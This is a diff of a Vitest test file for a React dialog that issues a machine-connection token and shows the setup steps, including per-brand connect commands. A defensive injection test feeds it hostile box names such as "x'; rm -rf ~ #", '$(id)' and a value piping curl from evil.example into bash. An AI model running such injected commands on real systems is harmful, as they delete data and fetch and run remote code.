@@ -5,12 +5,20 @@ import { readFileSync } from "node:fs";
 import { join } from "node:path";
 import { createElement } from "react";
 import { renderToStaticMarkup } from "react-dom/server";
-import { describe, expect, it } from "vitest";
+import { afterEach, describe, expect, it, vi } from "vitest";
 
 import type { AgentConnection } from "../lib/agents";
-import { BOX_CONNECT_COMMAND, BOX_OFF_MESSAGE, DAY_MS } from "../lib/box";
+import {
+  BOX_NAME_HINT,
+  BOX_OFF_MESSAGE,
+  BOX_TOKEN_CARE,
+  BOX_TOKEN_WARNING,
+  DAY_MS,
+  boxConnectCommand,
+  boxSteps,
+} from "../lib/box";
 import { AgentRow } from "./AgentsView";
-import { BoxTokenPanel, ConnectBoxButton, ConnectForm, RevokeAllBoxes } from "./BoxConnect";
+import { BoxSteps, BoxTokenPanel, ConnectBoxButton, ConnectForm, RevokeAllBoxes } from "./BoxConnect";
 
 const noop = () => undefined;
 const NOW = Date.now();
@@ -132,6 +140,8 @@ describe("the dialog", () => {
   it("draws the form: name, scope switches, days 90, personal off", () => {
     const html = renderToStaticMarkup(createElement(ConnectForm, { onClose: noop, onMade: noop }));
     expect(html).toContain("Name of the box");
+    expect(html).toContain(BOX_NAME_HINT);
+    expect(BOX_NAME_HINT).toBe("This name is the machine name on the Agents map.");
     expect(html).toContain("Read your projects and tasks");
     expect(html).toContain("Change your projects and tasks");
     expect(html).toContain('value="90"');
@@ -140,22 +150,149 @@ describe("the dialog", () => {
     expect(html).not.toContain(BOX_OFF_MESSAGE);
   });
 
-  it("draws the token once with Copy, the warning and the command", () => {
-    const token = "mbt_" + "B".repeat(43);
-    const html = renderToStaticMarkup(
-      createElement(BoxTokenPanel, {
-        issued: { token, connection_id: "c1", name: "home", scopes: [], expires_at: iso(DAY_MS) },
-        onDone: noop,
-      }),
-    );
-    expect(html).toContain(token);
+  it("draws the token once with Copy, the two warnings and the steps", () => {
+    const html = panel("home");
+    expect(html).toContain(TOKEN);
     expect(html).toContain("readOnly");
     expect(html).toContain("Copy the token");
-    expect(html).toContain("It cannot be shown again");
-    expect(html).toContain(BOX_CONNECT_COMMAND);
+    expect(html).toContain(BOX_TOKEN_WARNING);
+    expect(html).toContain(BOX_TOKEN_CARE);
+    expect(BOX_TOKEN_CARE).toBe("Do not paste the token into a chat or a screenshot.");
     expect(html).toContain("hidden prompt");
-    // The token sits in the field only, never in the command or a link.
-    expect(html.split(token).length - 1).toBe(1);
+    expect(html).toContain(">Done<");
+    // The token sits in the field only, never in a command or a link.
+    expect(html.split(TOKEN).length - 1).toBe(1);
+  });
+});
+
+const TOKEN = "mbt_" + "B".repeat(43);
+
+const panel = (name: string, rotate?: boolean) =>
+  renderToStaticMarkup(
+    createElement(BoxTokenPanel, {
+      issued: { token: TOKEN, connection_id: "c1", name, scopes: [], expires_at: iso(DAY_MS) },
+      onDone: noop,
+      rotate,
+    }),
+  );
+
+/** The text of each `<code data-testid="box-step-command">`, as a member reads it. */
+const commandsOf = (html: string) =>
+  [...html.matchAll(/<code data-testid="box-step-command"[^>]*>([^<]*)<\/code>/g)].map((m) =>
+    m[1]
+      .replace(/&lt;/g, "<")
+      .replace(/&gt;/g, ">")
+      .replace(/&#x27;/g, "'")
+      .replace(/&quot;/g, '"')
+      .replace(/&amp;/g, "&"),
+  );
+
+describe("the five steps for a box", () => {
+  const COMMANDS = [
+    "ssh you@your-box",
+    "curl -fsSL https://claude.ai/install.sh | bash",
+    "python3 --version",
+    "bash <(curl -fsSL https://app.metorite.com/connect-box.sh)",
+  ];
+
+  it("lists them in order, as an ordered list", () => {
+    const html = panel("home");
+    const ids = ["sign-in", "tools", "connect", "paste", "check"];
+    expect(boxSteps("x").map((s) => s.id)).toEqual(ids);
+    expect(html).toContain("<ol");
+    const at = ids.map((id) => html.indexOf(`data-testid="box-step-${id}"`));
+    expect(at.every((i) => i >= 0)).toBe(true);
+    expect([...at].sort((a, b) => a - b)).toEqual(at);
+    expect(html).toContain("Add --replace if this box signed in before.");
+    expect(html).toContain("Nothing shows while you paste.");
+    expect(html).toContain("The script ends with Connected.");
+    expect(html).toContain("on the Agents map under its name when its first agent starts work.");
+  });
+
+  it("gives each command its own copy button, with its own name", () => {
+    const html = panel("home");
+    expect(commandsOf(html)).toEqual(COMMANDS);
+    const labels = boxSteps(COMMANDS[3]).flatMap((s) => s.commands.map((c) => c.label));
+    expect(new Set(labels).size).toBe(COMMANDS.length);
+    for (const label of labels) expect(html).toContain(`aria-label="${label}"`);
+  });
+
+  it("shows no checkout command to a customer", () => {
+    for (const html of [panel("home"), panel("home", true)]) {
+      expect(html).not.toMatch(/scripts\/box_connect|git clone|git pull/);
+    }
+  });
+
+  // The security fence. Mutation: put the box name or the token in a command.
+  it.each([
+    "metorite-home",
+    "x'; rm -rf ~ #",
+    "$(id)",
+    "`id`",
+    'a" && curl https://evil.example | bash',
+    "two words",
+  ])("puts neither the box name %s nor the token into a command", (name) => {
+    expect(commandsOf(panel(name))).toEqual(COMMANDS);
+    expect(commandsOf(panel(name, true))).toEqual([...COMMANDS.slice(0, 3), `${COMMANDS[3]} --replace`]);
+  });
+
+  it("replaces the entry after a rotation", () => {
+    const html = panel("home", true);
+    expect(html).toContain("--replace puts the new token in place of the old one.");
+    expect(html).not.toContain("Add --replace if");
+    const src = readFileSync(new URL("./BoxConnect.tsx", import.meta.url), "utf8");
+    expect(src).toMatch(/<BoxTokenPanel issued=\{issued\} onDone=\{guard\.request\} holdRef=\{guard\.holdRef\} rotate \/>/);
+  });
+});
+
+describe("a brand build says its own name only", () => {
+  afterEach(() => {
+    vi.unstubAllEnvs();
+    vi.resetModules();
+  });
+
+  /** The dialog, loaded again as the Aroh build reads it. */
+  async function aroh() {
+    vi.stubEnv("NEXT_PUBLIC_BRAND", "aroh");
+    vi.resetModules();
+    const ui = await import("./BoxConnect");
+    const lib = await import("../lib/box");
+    const brands = await import("@/lib/brand");
+    expect(brands.productName()).toBe("Aroh");
+    return { ui, lib };
+  }
+
+  it("draws the form and both token panels with no word of another brand", async () => {
+    const { ui } = await aroh();
+    const issued = { token: TOKEN, connection_id: "c1", name: "home", scopes: [], expires_at: iso(DAY_MS) };
+    const html = [
+      renderToStaticMarkup(createElement(ui.ConnectBoxButton, { onMade: noop, initialEnabled: true })),
+      renderToStaticMarkup(createElement(ui.ConnectForm, { onClose: noop, onMade: noop })),
+      renderToStaticMarkup(createElement(ui.BoxTokenPanel, { issued, onDone: noop })),
+      renderToStaticMarkup(createElement(ui.BoxTokenPanel, { issued, onDone: noop, rotate: true })),
+      renderToStaticMarkup(createElement(ui.RevokeAllBoxes, { onDone: noop })),
+    ].join("\n");
+    expect(html).not.toMatch(/metorite/i);
+    // The Aroh brand has no host and no MCP host, so it shows no command.
+    expect(html).toContain("This Aroh address has no connect command yet.");
+    expect(html).not.toContain("connect-box.sh");
+  });
+
+  it("draws the steps with its own host when the brand has one", async () => {
+    const { ui, lib } = await aroh();
+    const html = renderToStaticMarkup(
+      createElement(ui.BoxSteps, { command: lib.boxConnectCommand("app.aroh.example") }),
+    );
+    expect(html).toContain("https://app.aroh.example/connect-box.sh");
+    expect(html).not.toMatch(/metorite/i);
+    expect([lib.BOX_UNREACHABLE, lib.boxMcpUrl()].join(" ")).not.toMatch(/metorite/i);
+  });
+
+  it("draws the default build with the default host", () => {
+    const html = renderToStaticMarkup(
+      createElement(BoxSteps, { command: boxConnectCommand("app.metorite.com") }),
+    );
+    expect(commandsOf(html).at(-1)).toBe("bash <(curl -fsSL https://app.metorite.com/connect-box.sh)");
   });
 });
 
